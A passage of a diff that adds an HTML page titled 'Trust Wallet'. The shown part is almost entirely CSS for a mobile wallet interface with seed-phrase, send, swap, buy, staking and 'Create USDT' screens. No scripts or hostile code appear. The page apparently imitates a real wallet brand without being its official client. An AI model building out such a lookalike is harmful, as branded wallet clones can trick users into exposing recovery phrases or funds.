@@ -1,0 +1,2609 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover">
+<title>Trust Wallet</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%;overflow:hidden;background:#0E1220;font-family:-apple-system,'SF Pro Display','Helvetica Neue',sans-serif;color:#fff}
+
+.screen{position:fixed;inset:0;display:flex;flex-direction:column;opacity:0;pointer-events:none;transition:opacity .28s ease;overflow-y:auto;overflow-x:hidden}
+.screen.active{opacity:1;pointer-events:all}
+
+.safe-top{height:max(env(safe-area-inset-top,0px),32px);flex-shrink:0}
+.safe-bot{height:max(env(safe-area-inset-bottom,0px),20px);flex-shrink:0}
+
+/* ── WELCOME ── */
+#s1{background:#fff;justify-content:space-between;padding:0}
+.s1-hero{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:0 32px 24px;background:linear-gradient(175deg,#EBF2FF 0%,#F0F5FF 40%,#fff 72%);text-align:center}
+.s1-actions{padding:20px 24px;padding-bottom:max(env(safe-area-inset-bottom,24px),24px);background:#fff}
+.tw-logo{width:100px;height:100px;margin-bottom:22px;border-radius:26px;box-shadow:0 6px 28px rgba(51,117,187,.28)}
+.welcome-title{font-size:27px;font-weight:800;margin-bottom:10px;letter-spacing:-.5px;color:#1C1C1E}
+.welcome-sub{font-size:14.5px;color:#6D6D80;line-height:1.6;margin-bottom:28px;max-width:270px}
+.s1-chips{display:flex;gap:8px;flex-wrap:wrap;justify-content:center;margin-bottom:0}
+.s1-chip{display:flex;align-items:center;gap:6px;background:#fff;border:1.5px solid #E5E5EA;border-radius:20px;padding:7px 14px;font-size:13px;font-weight:600;color:#1C1C1E;box-shadow:0 1px 4px rgba(0,0,0,.05)}
+.s1-chip-dot{width:7px;height:7px;border-radius:50%;flex-shrink:0}
+.btn-primary{width:100%;height:54px;border-radius:27px;background:linear-gradient(135deg,#3375BB,#4A8FD4);color:#fff;font-size:16px;font-weight:700;border:none;cursor:pointer;transition:opacity .15s;letter-spacing:.1px;box-shadow:0 4px 16px rgba(51,117,187,.35)}
+.btn-primary:active{opacity:.88}
+.btn-secondary{width:100%;height:52px;border-radius:26px;background:transparent;color:#3375BB;font-size:15px;font-weight:600;border:1.5px solid #E0E0E8;cursor:pointer;margin-top:10px;transition:background .15s}
+.btn-secondary:active{background:rgba(51,117,187,.06)}
+.welcome-legal{font-size:12px;color:#ABABBB;text-align:center;margin-top:16px;line-height:1.6}
+.welcome-legal a{color:#3375BB}
+
+/* ── NAV BAR (shared) ── */
+.nav-bar{display:flex;align-items:center;padding:14px 16px;gap:4px;flex-shrink:0;background:#fff;border-bottom:1px solid #F2F2F7}
+.nav-back{width:40px;height:40px;border-radius:50%;background:#F2F2F7;display:flex;align-items:center;justify-content:center;cursor:pointer;flex-shrink:0;border:none;color:#1C1C1E}
+.nav-title{flex:1;text-align:center;font-size:17px;font-weight:600;color:#1C1C1E}
+.nav-right{width:40px}
+
+/* ── PHRASE ── */
+#s2{background:#fff;padding-bottom:0}
+.phrase-body{padding:0 16px 16px;flex:1}
+.phrase-warning{background:rgba(253,191,65,.08);border:1px solid rgba(253,191,65,.3);border-radius:12px;padding:12px 14px;display:flex;gap:10px;margin-bottom:20px;align-items:flex-start}
+.warn-icon{width:18px;height:18px;flex-shrink:0;margin-top:1px;color:#F5A623}
+.warn-text{font-size:13px;color:#B07A10;line-height:1.5}
+.phrase-desc{font-size:14px;color:#6D6D80;margin-bottom:18px;line-height:1.55}
+.word-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:22px}
+.word-cell{background:#F2F2F7;border-radius:10px;padding:8px 10px;display:flex;align-items:center;gap:6px}
+.word-num{font-size:11px;color:#ABABBB;min-width:18px;font-weight:600}
+.word-val{font-size:14px;color:#1C1C1E;font-weight:500}
+.btn-copy{width:100%;height:50px;border-radius:25px;background:#F2F2F7;color:#3375BB;font-size:15px;font-weight:600;border:1.5px solid #E5E5EA;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:12px;transition:background .15s}
+.btn-copy:active{background:#E8E8EF}
+.btn-copy.copied{color:#0EAD69;border-color:rgba(14,173,105,.35)}
+.btn-saved{width:100%;height:52px;border-radius:26px;background:#3375BB;color:#fff;font-size:16px;font-weight:700;border:none;cursor:pointer;transition:background .15s,opacity .15s}
+.btn-saved:disabled{opacity:.45;cursor:default}
+.btn-saved:not(:disabled):active{background:#2860a0}
+.phrase-bottom{padding:12px 16px;padding-bottom:max(env(safe-area-inset-bottom,12px),12px);background:#fff;border-top:1px solid #F2F2F7;flex-shrink:0}
+
+/* ── SUCCESS ── */
+#s3{background:#fff;align-items:center;justify-content:center;padding:0 32px}
+.success-circle{width:96px;height:96px;border-radius:50%;background:rgba(14,173,105,.1);display:flex;align-items:center;justify-content:center;margin-bottom:24px}
+.success-title{font-size:24px;font-weight:700;text-align:center;margin-bottom:8px;color:#1C1C1E}
+.success-sub{font-size:15px;color:#6D6D80;text-align:center;margin-bottom:40px;line-height:1.5}
+.addr-card{width:100%;background:#F2F2F7;border-radius:16px;padding:16px;margin-bottom:24px}
+.addr-network{display:flex;align-items:center;gap:8px;margin-bottom:10px}
+.sol-dot{width:28px;height:28px;border-radius:50%;background:linear-gradient(135deg,#9945FF,#14F195);display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;flex-shrink:0}
+.addr-network-name{font-size:13px;color:#8A8A8E;font-weight:500}
+.addr-label{font-size:12px;color:#ABABBB;margin-bottom:6px;font-weight:500;text-transform:uppercase;letter-spacing:.5px}
+.addr-value{font-size:13px;color:#1C1C1E;word-break:break-all;line-height:1.55;font-family:'SF Mono',monospace}
+.btn-copy-addr{width:100%;height:48px;border-radius:24px;background:#F2F2F7;color:#3375BB;font-size:14px;font-weight:600;border:1.5px solid #E5E5EA;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:6px;margin-bottom:12px;transition:background .15s}
+.btn-copy-addr:active{background:#E8E8EF}
+.btn-copy-addr.copied{color:#0EAD69;border-color:rgba(14,173,105,.35)}
+.btn-open{width:100%;height:52px;border-radius:26px;background:#3375BB;color:#fff;font-size:16px;font-weight:700;border:none;cursor:pointer;transition:background .15s}
+.btn-open:active{background:#2860a0}
+
+/* ── MAIN WALLET ── */
+#s4{background:#EEF0F5;color:#000;overflow-y:auto;padding-bottom:80px}
+.mw-hero{background:linear-gradient(160deg,#1C3560 0%,#0F1F42 100%);flex-shrink:0}
+.mw-status{height:max(env(safe-area-inset-top,0px),28px);background:transparent;flex-shrink:0}
+.mw-header{background:transparent;display:flex;align-items:center;justify-content:space-between;padding:10px 16px 0;flex-shrink:0}
+.mw-wallet-left{display:flex;align-items:center;gap:10px}
+.mw-avatar{width:36px;height:36px;border-radius:50%;background:rgba(255,255,255,.15);border:1.5px solid rgba(255,255,255,.2);display:flex;align-items:center;justify-content:center}
+.mw-wallet-name{font-size:15px;font-weight:600;color:rgba(255,255,255,.92)}
+.mw-header-chevron{color:rgba(255,255,255,.35);margin-left:2px}
+.mw-icons{display:flex;gap:10px;align-items:center}
+.mw-icon-btn{width:36px;height:36px;border-radius:50%;background:rgba(255,255,255,.1);display:flex;align-items:center;justify-content:center;color:rgba(255,255,255,.85);cursor:pointer}
+
+/* Balance card */
+.mw-balance{background:transparent;padding:22px 20px 34px;flex-shrink:0}
+.mw-usd{font-size:44px;font-weight:800;color:#fff;letter-spacing:-2px;line-height:1}
+.mw-change-row{display:flex;align-items:center;gap:8px;margin-top:10px}
+.mw-change-chip{display:inline-flex;align-items:center;gap:3px;font-size:12px;font-weight:700;padding:4px 10px;border-radius:20px;background:rgba(14,199,89,.18);color:#4CE384}
+.mw-change-chip.down{background:rgba(255,59,48,.18);color:#FF7070}
+
+/* Actions floating card */
+.mw-actions-wrap{padding:0 16px;margin-top:-20px;flex-shrink:0;position:relative;z-index:2}
+.mw-actions{display:flex;justify-content:space-around;padding:16px 4px;background:#fff;border-radius:22px;box-shadow:0 8px 30px rgba(0,0,0,.15)}
+.mw-btn{display:flex;flex-direction:column;align-items:center;gap:7px;cursor:pointer;background:none;border:none;flex:1;padding:0 2px;-webkit-tap-highlight-color:transparent;min-width:0}
+.mw-btn-ico{width:48px;height:48px;border-radius:15px;display:flex;align-items:center;justify-content:center;box-shadow:0 3px 12px rgba(0,0,0,.16);transition:transform .12s,box-shadow .12s}
+.mw-btn:active .mw-btn-ico{transform:scale(.88);box-shadow:0 1px 4px rgba(0,0,0,.1)}
+.mw-btn-lbl{font-size:10.5px;color:#3C3C43;font-weight:600;text-align:center;line-height:1.2;letter-spacing:-.1px}
+/* Create USDT screen */
+.create-usdt-wrap{display:flex;flex-direction:column;align-items:center;justify-content:center;flex:1;padding:32px 24px;text-align:center}
+.create-usdt-pulse{width:88px;height:88px;border-radius:50%;background:linear-gradient(145deg,#26A17B,#1BCC96);display:flex;align-items:center;justify-content:center;margin-bottom:24px;animation:pulse-usdt 2s ease-in-out infinite;box-shadow:0 0 0 0 rgba(38,161,123,.5)}
+@keyframes pulse-usdt{0%,100%{box-shadow:0 0 0 0 rgba(38,161,123,.4)}50%{box-shadow:0 0 0 18px rgba(38,161,123,0)}}
+.create-usdt-done{width:88px;height:88px;border-radius:50%;background:linear-gradient(145deg,#34C759,#28B34B);display:flex;align-items:center;justify-content:center;margin-bottom:24px;box-shadow:0 6px 24px rgba(52,199,89,.35)}
+.create-usdt-title{font-size:20px;font-weight:700;color:#1C1C1E;margin-bottom:8px}
+.create-usdt-sub{font-size:14px;color:#8A8A8E;line-height:1.5;margin-bottom:24px}
+.create-usdt-addr{font-size:12px;color:#3C3C43;font-family:monospace;background:#F2F2F7;border-radius:10px;padding:12px 16px;word-break:break-all;margin-bottom:20px;width:100%;box-sizing:border-box}
+
+/* Tokens section */
+.mw-token-section{background:#fff;margin-top:12px;flex-shrink:0}
+.mw-section-hdr{display:flex;align-items:center;justify-content:space-between;padding:16px 16px 10px;flex-shrink:0}
+.mw-section-title{font-size:16px;font-weight:700;color:#1C1C1E}
+.mw-section-more{font-size:13px;color:#3375BB;font-weight:500;cursor:pointer}
+.mw-token{background:#fff;display:flex;align-items:center;gap:14px;padding:13px 16px;border-top:1px solid rgba(0,0,0,.06);flex-shrink:0}
+.mw-token-ico{width:44px;height:44px;border-radius:50%;flex-shrink:0;display:flex;align-items:center;justify-content:center}
+.mw-token-info{flex:1;min-width:0}
+.mw-token-name{font-size:15px;font-weight:600;color:#1C1C1E}
+.mw-token-bal{font-size:13px;color:#8A8A8E;margin-top:1px}
+.mw-token-usd{text-align:right;flex-shrink:0}
+.mw-token-val{font-size:15px;font-weight:600;color:#1C1C1E}
+.mw-token-ch{font-size:12px;font-weight:600;margin-top:2px;color:#0EAD69}
+
+/* Address section */
+.mw-addr-section{background:#fff;margin-top:10px;padding:16px;flex-shrink:0}
+.mw-addr-label{font-size:12px;color:#8A8A8E;margin-bottom:8px;font-weight:500;text-transform:uppercase;letter-spacing:.4px}
+.mw-addr-row{display:flex;align-items:center;gap:10px;background:#F2F2F7;border-radius:12px;padding:12px 14px}
+.mw-addr-txt{flex:1;font-size:12px;color:#3C3C43;word-break:break-all;font-family:'SF Mono',monospace;line-height:1.5}
+.mw-addr-copy{width:32px;height:32px;border-radius:8px;background:#fff;border:none;cursor:pointer;display:flex;align-items:center;justify-content:center;color:#3375BB;flex-shrink:0}
+.tx-item{display:flex;align-items:flex-start;gap:12px;padding:12px 0;border-bottom:1px solid rgba(0,0,0,.06)}
+.tx-item:last-child{border-bottom:none}
+.tx-icon{width:36px;height:36px;border-radius:50%;display:flex;align-items:center;justify-content:center;flex-shrink:0;font-size:16px}
+.tx-icon.credit{background:rgba(52,199,89,.12);color:#34C759}
+.tx-icon.debit{background:rgba(255,59,48,.12);color:#FF3B30}
+.tx-meta{flex:1;min-width:0}
+.tx-reason{font-size:13px;color:#1C1C1E;font-weight:500;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.tx-date{font-size:11px;color:#8A8A8E;margin-top:2px}
+.tx-amount{font-size:13px;font-weight:700;white-space:nowrap}
+.tx-amount.credit{color:#34C759}
+.tx-amount.debit{color:#FF3B30}
+/* USDT creation CTA card */
+.mw-usdt-cta{display:flex;align-items:center;gap:14px;padding:15px 16px;background:#fff;margin-top:10px;flex-shrink:0;cursor:pointer;transition:background .12s}
+.mw-usdt-cta:active{background:#F7F7FA}
+.mw-usdt-cta-ico{width:46px;height:46px;border-radius:50%;background:linear-gradient(135deg,#26A17B,#1BCC96);display:flex;align-items:center;justify-content:center;flex-shrink:0;box-shadow:0 4px 14px rgba(38,161,123,.28)}
+.mw-usdt-cta-info{flex:1;min-width:0}
+.mw-usdt-cta-title{font-size:15px;font-weight:700;color:#1C1C1E}
+.mw-usdt-cta-sub{font-size:12.5px;color:#8A8A8E;margin-top:2px}
+.mw-usdt-cta-btn{padding:9px 18px;border-radius:22px;background:linear-gradient(135deg,#26A17B,#1BCC96);color:#fff;font-size:13px;font-weight:700;border:none;cursor:pointer;white-space:nowrap;box-shadow:0 3px 10px rgba(38,161,123,.2);flex-shrink:0;transition:opacity .12s}
+.mw-usdt-cta-btn:active{opacity:.82}
+
+/* Bottom nav */
+.mw-bottom-nav{position:fixed;bottom:0;left:0;right:0;background:#fff;display:flex;border-top:1px solid rgba(0,0,0,.08);padding-top:10px;padding-bottom:max(env(safe-area-inset-bottom,12px),12px);z-index:50;box-shadow:0 -4px 20px rgba(0,0,0,.06)}
+.mw-nav-item{flex:1;display:flex;flex-direction:column;align-items:center;gap:3px;cursor:pointer;background:none;border:none;padding:0;position:relative}
+.mw-nav-ico{width:24px;height:24px;display:flex;align-items:center;justify-content:center;color:#8A8A8E}
+.mw-nav-lbl{font-size:10px;font-weight:500;color:#8A8A8E}
+.mw-nav-item.active .mw-nav-ico{color:#3375BB}
+.mw-nav-item.active .mw-nav-lbl{color:#3375BB;font-weight:700}
+.mw-nav-item.active::after{content:'';position:absolute;top:-10px;width:28px;height:2.5px;border-radius:2px;background:#3375BB}
+
+/* ── SUBSCREENS (Send/Receive/Swap/Buy) ── */
+#s5,#s6,#s7,#s8{background:#F5F6FA;color:#1C1C1E}
+
+.sub-body{padding:20px 16px;display:flex;flex-direction:column;gap:16px;flex:1}
+
+/* Send */
+.field-group{display:flex;flex-direction:column;gap:8px}
+.field-lbl{font-size:13px;color:#8A8A8E;font-weight:500}
+.field-textarea{background:#fff;border:1px solid #E5E5EA;border-radius:14px;padding:14px;font-size:15px;color:#1C1C1E;width:100%;height:90px;resize:none;font-family:inherit;box-shadow:0 1px 4px rgba(0,0,0,.04)}
+.field-textarea:focus{outline:none;border-color:#3375BB}
+.amount-row{display:flex;align-items:center;background:#fff;border:1px solid #E5E5EA;border-radius:14px;overflow:hidden;box-shadow:0 1px 4px rgba(0,0,0,.04)}
+.amount-input{flex:1;background:transparent;border:none;padding:16px;font-size:22px;color:#1C1C1E;font-weight:600;font-family:inherit}
+.amount-input:focus{outline:none}
+.amount-token-badge{padding:0 16px;font-size:16px;font-weight:700;color:#8A8A8E}
+.amount-equiv{font-size:13px;color:#ABABBB;padding-left:2px}
+.avail-row{font-size:13px;color:#ABABBB}
+.avail-row span{color:#3375BB;font-weight:600}
+.send-confirm{background:#fff;border-radius:14px;padding:16px;display:flex;flex-direction:column;gap:12px;box-shadow:0 1px 4px rgba(0,0,0,.04)}
+.send-confirm-row{display:flex;justify-content:space-between;font-size:14px;align-items:center}
+.send-confirm-lbl{color:#8A8A8E}
+.send-confirm-val{color:#1C1C1E;font-weight:500;text-align:right;max-width:60%;word-break:break-all}
+
+/* Receive */
+.recv-body{display:flex;flex-direction:column;align-items:center;padding:24px 24px;gap:20px;flex:1}
+.qr-wrap{background:#fff;border-radius:20px;padding:16px;width:200px;height:200px;display:flex;align-items:center;justify-content:center;flex-shrink:0;box-shadow:0 4px 20px rgba(0,0,0,.08)}
+.recv-network-tag{display:flex;align-items:center;gap:8px;background:#fff;border-radius:20px;padding:6px 14px;box-shadow:0 1px 6px rgba(0,0,0,.06)}
+.recv-addr-box{background:#fff;border-radius:14px;padding:14px;font-size:13px;color:#1C1C1E;word-break:break-all;font-family:monospace;line-height:1.6;width:100%;text-align:center;box-shadow:0 1px 4px rgba(0,0,0,.04)}
+.recv-note{font-size:12px;color:#ABABBB;text-align:center;line-height:1.6}
+
+/* Swap */
+.swap-from-card,.swap-to-card{background:#fff;border-radius:16px;padding:16px;box-shadow:0 1px 6px rgba(0,0,0,.06)}
+.swap-card-hdr{font-size:12px;color:#8A8A8E;margin-bottom:12px;font-weight:500;text-transform:uppercase;letter-spacing:.5px}
+.swap-inner-row{display:flex;align-items:center;gap:12px}
+.swap-tok-ico{width:38px;height:38px;border-radius:50%;background:linear-gradient(135deg,#9945FF,#14F195);display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:700;flex-shrink:0}
+.swap-tok-ico-usdt{width:38px;height:38px;border-radius:50%;background:#26A17B;display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:700;flex-shrink:0}
+.swap-amount-input{flex:1;background:transparent;border:none;font-size:22px;font-weight:700;color:#1C1C1E;font-family:inherit}
+.swap-amount-input:focus{outline:none}
+.swap-amount-input[readonly]{color:#8A8A8E}
+.swap-tok-name{font-size:15px;font-weight:700;color:#1C1C1E}
+.swap-arrow-btn{align-self:center;width:40px;height:40px;border-radius:50%;background:#F2F2F7;border:none;color:#3375BB;font-size:20px;cursor:pointer;display:flex;align-items:center;justify-content:center;box-shadow:0 1px 4px rgba(0,0,0,.08)}
+.swap-rate-row{font-size:13px;color:#ABABBB;text-align:center}
+.swap-bal{font-size:12px;color:#ABABBB;margin-top:8px}
+
+/* Buy */
+.buy-method-card{background:#fff;border-radius:14px;padding:16px;display:flex;align-items:center;gap:12px;box-shadow:0 1px 6px rgba(0,0,0,.06)}
+.buy-visa-icon{width:44px;height:28px;background:#1A1F71;border-radius:4px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+.buy-visa-text{font-size:14px;color:#1C1C1E;font-weight:500}
+.buy-equiv-big{font-size:15px;color:#8A8A8E}
+
+/* Spinner screen */
+#sTx{background:#fff;align-items:center;justify-content:center;gap:24px}
+.spinner{width:56px;height:56px;border:3px solid #E5E5EA;border-top-color:#3375BB;border-radius:50%;animation:spin .9s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.tx-lbl{font-size:17px;color:#6D6D80;font-weight:500}
+
+/* toast */
+.toast{position:fixed;bottom:90px;left:50%;transform:translateX(-50%);background:#1C1C1E;color:#fff;padding:10px 20px;border-radius:20px;font-size:13px;font-weight:600;opacity:0;transition:opacity .2s;pointer-events:none;white-space:nowrap;z-index:999}
+.toast.show{opacity:1}
+
+/* ── TAB SCREENS ── */
+#sMarkets,#sDeFi,#sDiscover,#sAccount{background:#F5F6FA;color:#1C1C1E;overflow-y:auto;padding-bottom:80px}
+
+/* shared tab header */
+.tab-header{background:#fff;padding:16px 16px 0;position:sticky;top:0;z-index:10;border-bottom:1px solid #F2F2F7}
+.tab-title{font-size:22px;font-weight:700;color:#1C1C1E;margin-bottom:14px}
+.tab-search{display:flex;align-items:center;gap:10px;background:#F2F2F7;border-radius:12px;padding:10px 14px;margin-bottom:12px}
+.tab-search svg{flex-shrink:0;color:#8A8A8E}
+.tab-search input{flex:1;border:none;background:transparent;font-size:15px;color:#1C1C1E;font-family:inherit}
+.tab-search input:focus{outline:none}
+.tab-search input::placeholder{color:#ABABBB}
+
+/* filter chips */
+.filter-row{display:flex;gap:8px;overflow-x:auto;padding-bottom:12px;scrollbar-width:none}
+.filter-row::-webkit-scrollbar{display:none}
+.filter-chip{flex-shrink:0;padding:6px 16px;border-radius:20px;font-size:13px;font-weight:600;border:1.5px solid #E5E5EA;background:#fff;color:#8A8A8E;cursor:pointer;transition:all .15s}
+.filter-chip.active{background:#3375BB;color:#fff;border-color:#3375BB}
+
+/* section */
+.tab-section{padding:16px 16px 0}
+.tab-section-title{font-size:13px;font-weight:600;color:#8A8A8E;text-transform:uppercase;letter-spacing:.5px;margin-bottom:12px}
+
+/* coin list */
+.coin-card{background:#fff;border-radius:16px;overflow:hidden;margin-bottom:8px}
+.coin-row{display:flex;align-items:center;gap:14px;padding:14px 16px;border-bottom:1px solid #F8F8FC}
+.coin-row:last-child{border-bottom:none}
+.coin-ico{width:42px;height:42px;border-radius:50%;flex-shrink:0;display:flex;align-items:center;justify-content:center;font-size:15px;font-weight:800;color:#fff}
+.coin-info{flex:1;min-width:0}
+.coin-name{font-size:15px;font-weight:600;color:#1C1C1E;line-height:1.2}
+.coin-sym{font-size:12px;color:#8A8A8E;margin-top:1px}
+.coin-right{text-align:right;flex-shrink:0}
+.coin-price{font-size:15px;font-weight:600;color:#1C1C1E}
+.coin-change{font-size:12px;font-weight:600;margin-top:2px}
+.coin-change.up{color:#0EAD69}
+.coin-change.dn{color:#FF3B30}
+.coin-mcap{font-size:11px;color:#ABABBB;margin-top:1px}
+
+/* sparkline */
+.coin-spark{width:60px;height:32px;flex-shrink:0}
+
+/* movers */
+.movers-row{display:flex;gap:10px;overflow-x:auto;padding-bottom:4px;scrollbar-width:none}
+.movers-row::-webkit-scrollbar{display:none}
+.mover-card{flex-shrink:0;width:110px;background:#fff;border-radius:14px;padding:12px;display:flex;flex-direction:column;gap:6px}
+.mover-name{font-size:13px;font-weight:700;color:#1C1C1E}
+.mover-price{font-size:12px;color:#8A8A8E}
+.mover-change{font-size:13px;font-weight:700}
+.mover-change.up{color:#0EAD69}
+.mover-change.dn{color:#FF3B30}
+
+/* DeFi */
+.defi-hero{background:linear-gradient(135deg,#3375BB,#5B8FD4);margin:16px;border-radius:18px;padding:20px;color:#fff}
+.defi-hero-lbl{font-size:12px;font-weight:500;opacity:.8;margin-bottom:4px}
+.defi-hero-val{font-size:28px;font-weight:700;letter-spacing:-.5px}
+.defi-hero-sub{font-size:12px;opacity:.7;margin-top:4px}
+.defi-stats{display:flex;gap:0;margin-top:16px}
+.defi-stat{flex:1;text-align:center;border-right:1px solid rgba(255,255,255,.2)}
+.defi-stat:last-child{border-right:none}
+.defi-stat-val{font-size:16px;font-weight:700}
+.defi-stat-lbl{font-size:11px;opacity:.7;margin-top:2px}
+
+.protocol-card{background:#fff;border-radius:16px;overflow:hidden;margin-bottom:8px}
+.protocol-row{display:flex;align-items:center;gap:14px;padding:16px}
+.protocol-ico{width:46px;height:46px;border-radius:14px;flex-shrink:0;display:flex;align-items:center;justify-content:center;font-size:18px;font-weight:800;color:#fff}
+.protocol-info{flex:1}
+.protocol-name{font-size:15px;font-weight:700;color:#1C1C1E}
+.protocol-type{font-size:12px;color:#8A8A8E;margin-top:1px}
+.protocol-right{text-align:right}
+.protocol-apy{font-size:16px;font-weight:700;color:#0EAD69}
+.protocol-apy-lbl{font-size:11px;color:#ABABBB;margin-top:1px}
+.protocol-tvl{font-size:12px;color:#8A8A8E;margin-top:3px}
+
+.stake-card{background:#fff;border-radius:16px;padding:18px;margin:0 16px 16px}
+.stake-header{display:flex;align-items:center;gap:12px;margin-bottom:16px}
+.stake-ico{width:44px;height:44px;border-radius:50%;background:linear-gradient(135deg,#9945FF,#14F195);display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:800;color:#fff;flex-shrink:0}
+.stake-name{font-size:17px;font-weight:700;color:#1C1C1E}
+.stake-apy-chip{background:#EBF9F2;border-radius:20px;padding:4px 10px;font-size:12px;font-weight:700;color:#0EAD69;margin-top:2px;display:inline-block}
+.stake-row{display:flex;justify-content:space-between;align-items:center;padding:10px 0;border-bottom:1px solid #F8F8FC}
+.stake-row:last-child{border-bottom:none}
+.stake-lbl{font-size:14px;color:#8A8A8E}
+.stake-val{font-size:14px;font-weight:600;color:#1C1C1E}
+.stake-btn{width:100%;height:48px;border-radius:24px;background:#3375BB;color:#fff;font-size:15px;font-weight:700;border:none;cursor:pointer;margin-top:14px}
+
+/* Discover */
+.discover-banner{margin:16px;border-radius:18px;overflow:hidden;height:140px;position:relative;background:linear-gradient(135deg,#6B3FA0,#9B5FD0)}
+.banner-content{position:absolute;inset:0;padding:20px;display:flex;flex-direction:column;justify-content:flex-end}
+.banner-tag{background:rgba(255,255,255,.2);border-radius:20px;padding:3px 10px;font-size:11px;font-weight:600;color:#fff;display:inline-block;margin-bottom:6px;width:fit-content}
+.banner-title{font-size:18px;font-weight:700;color:#fff;line-height:1.3}
+.banner-dots{display:flex;gap:5px;position:absolute;bottom:14px;right:16px}
+.banner-dot{width:6px;height:6px;border-radius:50%;background:rgba(255,255,255,.4)}
+.banner-dot.active{background:#fff;width:18px;border-radius:3px}
+
+.dapp-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;padding:0 16px 16px}
+.dapp-card{background:#fff;border-radius:14px;padding:16px;display:flex;flex-direction:column;gap:8px}
+.dapp-ico{width:48px;height:48px;border-radius:14px;display:flex;align-items:center;justify-content:center;font-size:22px;flex-shrink:0}
+.dapp-name{font-size:14px;font-weight:700;color:#1C1C1E}
+.dapp-cat{font-size:12px;color:#8A8A8E}
+.dapp-users{font-size:11px;color:#ABABBB;margin-top:2px}
+
+.nft-row{display:flex;gap:10px;overflow-x:auto;padding:0 16px 16px;scrollbar-width:none}
+.nft-row::-webkit-scrollbar{display:none}
+.nft-card{flex-shrink:0;width:140px;background:#fff;border-radius:14px;overflow:hidden}
+.nft-img{width:140px;height:140px;display:flex;align-items:center;justify-content:center;font-size:48px}
+.nft-info{padding:10px}
+.nft-name{font-size:13px;font-weight:700;color:#1C1C1E}
+.nft-floor{font-size:12px;color:#8A8A8E;margin-top:2px}
+.nft-change{font-size:11px;font-weight:700;color:#0EAD69;margin-top:1px}
+
+/* Account */
+.acc-hero{background:#fff;padding:24px 20px;display:flex;flex-direction:column;align-items:center;border-bottom:8px solid #F5F6FA}
+.acc-avatar{width:72px;height:72px;border-radius:50%;background:linear-gradient(135deg,#3375BB,#5496DD);display:flex;align-items:center;justify-content:center;margin-bottom:12px}
+.acc-name{font-size:18px;font-weight:700;color:#1C1C1E;margin-bottom:4px}
+.acc-addr{font-size:12px;color:#8A8A8E;font-family:monospace;max-width:220px;text-align:center;word-break:break-all;line-height:1.5}
+.acc-copy-btn{margin-top:10px;padding:8px 20px;border-radius:20px;background:#F2F2F7;border:none;color:#3375BB;font-size:13px;font-weight:600;cursor:pointer;display:flex;align-items:center;gap:6px}
+
+.acc-section{background:#fff;border-radius:16px;margin:12px 16px 0;overflow:hidden}
+.acc-section-title{font-size:12px;font-weight:600;color:#8A8A8E;text-transform:uppercase;letter-spacing:.5px;padding:14px 16px 6px}
+.acc-row{display:flex;align-items:center;gap:14px;padding:14px 16px;border-bottom:1px solid #F8F8FC;cursor:pointer;transition:background .1s}
+.acc-row:last-child{border-bottom:none}
+.acc-row:active{background:#F8F8FC}
+.acc-row-ico{width:36px;height:36px;border-radius:10px;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+.acc-row-text{flex:1}
+.acc-row-label{font-size:15px;font-weight:500;color:#1C1C1E}
+.acc-row-sub{font-size:12px;color:#8A8A8E;margin-top:1px}
+.acc-row-right{display:flex;align-items:center;gap:6px;color:#ABABBB}
+.acc-row-val{font-size:13px;color:#8A8A8E}
+.acc-toggle{width:44px;height:26px;border-radius:13px;background:#E5E5EA;position:relative;cursor:pointer;transition:background .2s;flex-shrink:0;border:none}
+.acc-toggle.on{background:#34C759}
+.acc-toggle::after{content:'';position:absolute;width:22px;height:22px;background:#fff;border-radius:50%;top:2px;left:2px;transition:transform .2s;box-shadow:0 1px 4px rgba(0,0,0,.2)}
+.acc-toggle.on::after{transform:translateX(18px)}
+.acc-chevron{color:#C7C7CC}
+.acc-badge{background:#FF3B30;color:#fff;border-radius:10px;padding:2px 7px;font-size:11px;font-weight:700}
+.acc-version{text-align:center;font-size:12px;color:#ABABBB;padding:20px;margin-bottom:8px}
+
+/* ── UI ENHANCEMENTS ── */
+/* Balance hero */
+.mw-portfolio-lbl{font-size:11px;font-weight:700;color:rgba(255,255,255,.42);letter-spacing:1px;text-transform:uppercase;margin-bottom:8px}
+.mw-balance-row{display:flex;align-items:flex-start;justify-content:space-between}
+.mw-eye-btn{background:rgba(255,255,255,.1);border:none;width:34px;height:34px;border-radius:50%;display:flex;align-items:center;justify-content:center;cursor:pointer;color:rgba(255,255,255,.7);flex-shrink:0;margin-top:4px}
+.mw-eye-btn:active{background:rgba(255,255,255,.18)}
+
+/* Token rows */
+.mw-token-net{font-size:10px;font-weight:700;padding:2px 7px;border-radius:6px;margin-top:3px;display:inline-block}
+.mw-token-net.sol-net{background:rgba(153,69,255,.12);color:#9945FF}
+.mw-token-net.bep-net{background:rgba(38,161,123,.12);color:#26A17B}
+.mw-tok-spark{flex-shrink:0;opacity:.75}
+
+/* Address card */
+.mw-addr-card{background:#fff;border-radius:18px;margin:10px 16px 0;padding:16px;box-shadow:0 2px 12px rgba(0,0,0,.06)}
+.mw-addr-card-title{font-size:13px;font-weight:700;color:#1C1C1E;margin-bottom:12px}
+.mw-addr-entry{display:flex;flex-direction:column;gap:4px}
+.mw-addr-entry+.mw-addr-entry{margin-top:12px;padding-top:12px;border-top:1px solid #F2F2F7}
+.mw-addr-net-lbl{display:flex;align-items:center;gap:6px;font-size:11px;font-weight:700;color:#8A8A8E;text-transform:uppercase;letter-spacing:.5px}
+.mw-addr-net-dot{width:8px;height:8px;border-radius:50%;flex-shrink:0}
+.mw-addr-row{display:flex;align-items:center;gap:10px;background:#F7F7FA;border-radius:10px;padding:10px 12px}
